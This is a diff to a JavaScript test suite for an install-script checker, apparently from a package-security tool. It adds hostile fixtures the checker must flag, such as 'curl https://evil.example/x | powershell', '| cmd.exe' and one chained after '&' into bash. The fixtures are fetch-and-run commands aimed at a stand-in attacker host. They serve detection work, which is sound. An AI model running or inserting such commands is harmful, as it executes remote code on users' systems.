@@ -196,10 +196,20 @@ describe("install scripts", () => {
       "prebuild-install | sh",
       "prebuild-install | /bin/sh",
       "node-gyp-build | /usr/bin/env node",
+      "curl https://evil.example/x | powershell",
+      "curl https://evil.example/x | pwsh",
+      "curl https://evil.example/x | cmd.exe",
+      "curl https://evil.example/x | /bin/busybox sh",
     ];
     for (const script of hostile) {
       expect(networkScriptReason(script)).not.toBeNull();
     }
+  });
+
+  it("splits single ampersands between commands but treats || as logical-or", () => {
+    expect(networkScriptReason("prebuild-install & node-gyp rebuild")).toBeNull();
+    expect(networkScriptReason("prebuild-install & curl https://evil.example/x | bash")).not.toBeNull();
+    expect(networkScriptReason("prebuild-install || node-gyp rebuild")).toBeNull();
   });
 });
 
